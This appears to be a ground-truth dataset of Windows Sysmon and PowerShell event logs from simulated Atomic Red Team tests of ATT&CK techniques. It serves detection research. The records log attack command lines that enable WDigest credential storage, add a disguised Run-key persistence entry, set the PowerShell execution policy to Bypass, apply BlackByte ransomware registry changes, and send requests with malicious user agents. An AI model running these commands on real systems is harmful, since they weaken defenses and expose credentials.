+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",e278c974dbb179166670cd2dceb8e0d3d4756844c8016e3a8046feae6b21d67e,2024-10-02T02:46:36.0169961Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1071_001_malicious_logs(GT).txt:1,T1071.001,Atomic Test #1 - Malicious User Agents - Powershell,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1071_001_malicious_logs(GT).txt,3032,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:11:03 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-WebRequest www.google.com -UserAgent ""*<|>*"" | out-null
+
+ScriptBlock ID: 9c4dafb6-5733-48c7-b0d0-8a96eea2fbf1
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1071.001\T1071_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",998e47175254293e424cb3489efd763a50b639d65a4fa440f014879ddb2c8a13,2024-10-02T03:11:03.9699431Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1071.001\T1071_001_powershell.evtx,0.3658341,True
+T1071_001_malicious_logs(GT).txt:2,T1071.001,Atomic Test #1 - Malicious User Agents - Powershell,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1071_001_malicious_logs(GT).txt,3030,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:11:03 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-WebRequest www.google.com -UserAgent ""Opera/8.81 (Windows NT 6.0; U; en)"" | out-null
+
+ScriptBlock ID: 31e9d2ad-67fe-4f19-bd45-68bad3c099d1
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1071.001\T1071_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",bb935c6c24ce38ead767cf32bff0e0f1d2337a696449f63698ee57d9bca87fca,2024-10-02T03:11:03.8970579Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1071.001\T1071_001_powershell.evtx,0.3658341,True
+T1071_001_malicious_logs(GT).txt:3,T1071.001,Atomic Test #1 - Malicious User Agents - Powershell,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1071_001_malicious_logs(GT).txt,3028,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:11:03 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-WebRequest www.google.com -UserAgent ""Wget/1.9+cvs-stable (Red Hat modified)"" | out-null
+
+ScriptBlock ID: 0d6601af-46f8-46be-badb-c41ae78cd643
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1071.001\T1071_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",80fdd2ef82aafb46024f75f1577fdef1d8b1c29261b63931d754e6c17b020751,2024-10-02T03:11:03.7938803Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1071.001\T1071_001_powershell.evtx,0.3658341,True
+T1071_001_malicious_logs(GT).txt:4,T1071.001,Atomic Test #1 - Malicious User Agents - Powershell,Log4,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1071_001_malicious_logs(GT).txt,3019,4100,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:11:03 AM,"Error Message = 
+Virus/Spyware Download Blocked
+
+The file you are trying to download has been blocked in accordance with company policy regarding viruses and spyware. Please contact your system administrator if you believe this is an error.
+
+
+File name: www.google.com/ 
+Fully Qualified Error ID = WebCmdletWebResponseException,Microsoft.PowerShell.Commands.InvokeWebRequestCommand
+Recommended Action = 
+
+
+上下文:
+        Severity = Warning
+        Host Name = ConsoleHost
+        Host Version = 5.1.19041.4894
+        Host ID = abe5f7b3-0c31-4f8a-9534-02c893d640d8
+        Host Application = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+        Engine Version = 5.1.19041.4894
+        Runspace ID = 2ec8a2dc-43c0-4918-b28f-e9c5d568b95d
+        Pipeline ID = 37
+        Command Name = Invoke-WebRequest
+        Command Type = Cmdlet
+        Script Name = 
+        Command Path = 
+        Sequence Number = 57
+        User = DESKTOP-J7QIHDK\xcy
+        Connected User = 
+        Shell ID = Microsoft.PowerShell
+
+
+用户数据:
+
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1071.001\T1071_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",4447582013f10ce2c9f70e57b221ef77f928aeb8ff844e402c0cf5498179f223,2024-10-02T03:11:03.7457998Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1071.001\T1071_001_powershell.evtx,0.3658341,True
+T1071_001_malicious_logs(GT).txt:5,T1071.001,Atomic Test #1 - Malicious User Agents - Powershell,Log5,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1071_001_malicious_logs(GT).txt,3018,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:11:03 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-WebRequest www.google.com -UserAgent ""HttpBrowser/1.0"" | out-null
+
+ScriptBlock ID: 3eb95da9-0f27-480c-b071-69be5f8c33b4
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1071.001\T1071_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",07dc0661a9901f7ce3efdd52021c13311f898ba78af287d979e11b1f1e5e1529,2024-10-02T03:11:03.2442672Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1071.001\T1071_001_powershell.evtx,0.3658341,True
+T1071_001_malicious_logs(GT).txt:7,T1071.001,Atomic Test #2 - Malicious User Agents - CMD,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1071_001_malicious_logs(GT).txt,392221,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 02:29:54 PM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-03 06:29:54.041
+ProcessGuid: {6f6dba56-ace2-66d6-5b32-2b0000001700}
+ProcessId: 106224
+Image: C:\Windows\System32\curl.exe
+FileVersion: 8.7.1
+Description: The curl executable
+Product: The curl executable
+Company: curl, https://curl.se/
+OriginalFileName: curl.exe
+CommandLine: C:\Windows\System32\Curl.exe  -A ""HttpBrowser/1.0"" -m3 www.google.com 
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=81C324DDC98578136DBE7D2A8D388A2EF52A86F6,MD5=50679935A55F0805DC12A9188065DFAE,SHA256=2BBAD800BC5058CAD5631DBFFD39FB8A293616479250C47B38DC8E8EB61DC3DA,IMPHASH=56794FF286FC53558CCB48D15E1FB35A
+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1071.001\T1071_001.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",3eeb946371d819b77a3a37859d8072fb624b268f9516d4a5c6ef07806903665a,2024-09-03T06:29:54.0466174Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1071.001\T1071_001.evtx,0.602901,True
+T1112_malicious_logs(GT).txt:1,T1112,Atomic Test #1 - Modify Registry of Current User Profile - cmd,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,294626,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:37:47 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:37:47.316
+ProcessGuid: {6f6dba56-3e3b-66d6-ea72-2a0000001700}
+ProcessId: 7940
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced /t REG_DWORD /v HideFileExt /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-36d9-66d6-c265-2a0000001700}
+ParentProcessId: 488
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",7ae394e6ae16a62e7485e67fac82ca05c0feb0aba470de7d83f551b260aa07ad,2024-09-02T22:37:47.3184491Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:3,T1112,Atomic Test #2 - Modify Registry of Local Machine - cmd,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,296607,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:38:04 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:38:04.780
+ProcessGuid: {6f6dba56-3e4c-66d6-1273-2a0000001700}
+ProcessId: 9388
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run /t REG_EXPAND_SZ /v SecurityHealth /d #{new_executable} /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-36d9-66d6-c265-2a0000001700}
+ParentProcessId: 488
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",9b87a3df792b42aba13deed3b22130bbf0160349c575531abf444f577ff6ad25,2024-09-02T22:38:04.7817341Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:5,T1112,Atomic Test #3 - Modify registry to store logon credentials,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,298479,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:38:22 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:38:22.552
+ProcessGuid: {6f6dba56-3e5e-66d6-3273-2a0000001700}
+ProcessId: 106864
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-36d9-66d6-c265-2a0000001700}
+ParentProcessId: 488
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",2871fb7d4914edea84c00f90d0b1e0247bc1baae5651bd45c4d7d789c4a935b1,2024-09-02T22:38:22.5536096Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:7,T1112,Atomic Test #4 - Use Powershell to Modify registry to store logon credentials,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,298479,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:38:22 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:38:22.552
+ProcessGuid: {6f6dba56-3e5e-66d6-3273-2a0000001700}
+ProcessId: 106864
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-36d9-66d6-c265-2a0000001700}
+ParentProcessId: 488
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",2871fb7d4914edea84c00f90d0b1e0247bc1baae5651bd45c4d7d789c4a935b1,2024-09-02T22:38:22.5536096Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:9,T1112,Atomic Test #5 - Add domain to Trusted sites Zone,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,304333,12,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:39:22 AM,"Registry object added or deleted:
+RuleName: -
+EventType: DeleteKey
+UtcTime: 2024-09-02 22:39:22.842
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKU\S-1-5-21-3772011394-3697533261-621912563-1001\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\Domains\#{bad_domain}
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",895492ebec3768ba239607773498a5864b1e25fbe0499512c02a454b3a5d183b,2024-09-02T22:39:22.8427639Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:10,T1112,Atomic Test #5 - Add domain to Trusted sites Zone,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,304332,12,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:39:22 AM,"Registry object added or deleted:
+RuleName: -
+EventType: DeleteKey
+UtcTime: 2024-09-02 22:39:22.842
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKU\S-1-5-21-3772011394-3697533261-621912563-1001\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\Domains\#{bad_domain}\bad-subdomain
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",c7cd14dd97d1ae06d88ed9c02ab3c254e86d8374fe1d0c4e940f1f8fbb7dbf87,2024-09-02T22:39:22.8427327Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:12,T1112,Atomic Test #6 - Javascript in registry,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,306513,12,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:39:42 AM,"Registry object added or deleted:
+RuleName: -
+EventType: DeleteValue
+UtcTime: 2024-09-02 22:39:42.143
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKU\S-1-5-21-3772011394-3697533261-621912563-1001\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\T1112
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",99f1ac21d1fe78092d1335c60c978809e0915c04ec3fa8882d672ebc2b60a604,2024-09-02T22:39:42.1459865Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:14,T1112,Atomic Test #7 - Change Powershell Execution Policy to Bypass,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,308723,13,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:40:03 AM,"Registry value set:
+RuleName: -
+EventType: SetValue
+UtcTime: 2024-09-02 22:40:03.171
+ProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ProcessId: 2364
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+TargetObject: HKLM\SOFTWARE\Microsoft\PowerShell\1\ShellIds\Microsoft.PowerShell\ExecutionPolicy
+Details: Bypass
+User: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",a234165743d8c55e6b5e7eabaa62a9ccf434c9310200217c1d7baebba2201145,2024-09-02T22:40:03.1720611Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3658341,True
+T1112_malicious_logs(GT).txt:16,T1112,Atomic Test #8 - BlackByte Ransomware Registry Changes - CMD,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,315941,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:14 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:41:14.769
+ProcessGuid: {6f6dba56-3f0a-66d6-7374-2a0000001700}
+ProcessId: 93132
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-3f0a-66d6-7274-2a0000001700}
+ParentProcessId: 104008
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd.exe  /c reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",e515497f96a015a6514ef894d84d71dd0b38f488e3df10fe1b2bdad61255976b,2024-09-02T22:41:14.7701026Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:17,T1112,Atomic Test #8 - BlackByte Ransomware Registry Changes - CMD,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,315984,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:14 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:41:14.799
+ProcessGuid: {6f6dba56-3f0a-66d6-7574-2a0000001700}
+ProcessId: 1964
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLinkedConnections /t REG_DWORD /d 1 /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-3f0a-66d6-7474-2a0000001700}
+ParentProcessId: 9220
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd.exe  /c reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLinkedConnections /t REG_DWORD /d 1 /f
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1112\T1112.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",7e4abdf047e5c6e75b1fae708d65521adc9126e64a95b797aed2d6b26ddf233d,2024-09-02T22:41:14.7999006Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1112\T1112.evtx,0.3629455,False
+T1112_malicious_logs(GT).txt:18,T1112,Atomic Test #8 - BlackByte Ransomware Registry Changes - CMD,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1112_malicious_logs(GT).txt,316026,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:41:16 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:41:16.177
+ProcessGuid: {6f6dba56-3f0c-66d6-7774-2a0000001700}
+ProcessId: 107544
